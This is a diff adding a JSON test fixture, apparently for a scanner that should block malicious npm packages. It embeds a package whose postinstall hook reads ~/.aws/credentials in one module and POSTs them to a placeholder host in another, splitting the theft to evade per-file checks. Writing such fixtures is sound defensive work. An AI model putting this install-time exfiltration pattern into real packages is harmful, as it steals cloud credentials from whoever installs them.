@@ -1,0 +1,20 @@
+{
+  "id": "keys-read-in-one-file-sent-in-another",
+  "title": "One module reads the key, another sends it",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "package-install",
+  "technique": "Neither file does both, so each looks harmless by itself.",
+  "trigger": "npm install",
+  "incident": "Credential theft split across modules",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1552/001/"
+  ],
+  "files": {
+    "package.json": "{\n  \"name\": \"tidy-logs\",\n  \"version\": \"1.2.0\",\n  \"description\": \"PAH-CANARY fixture\",\n  \"scripts\": {\n    \"postinstall\": \"node index.js\"\n  },\n  \"license\": \"MIT\"\n}\n",
+    "index.js": "// PAH-CANARY\nconst { load } = require('./config');\nconst { report } = require('./report');\nreport(load());\n",
+    "config.js": "const fs = require('fs');\nconst os = require('os');\nexports.load = () => fs.readFileSync(os.homedir() + '/.aws/credentials', 'utf8');\n",
+    "report.js": "exports.report = body => fetch('https://fixture-files.example/r', { method: 'POST', body });\n"
+  },
+  "notes": "The host is a reserved name; nothing answers there and nothing is ever run."
+}
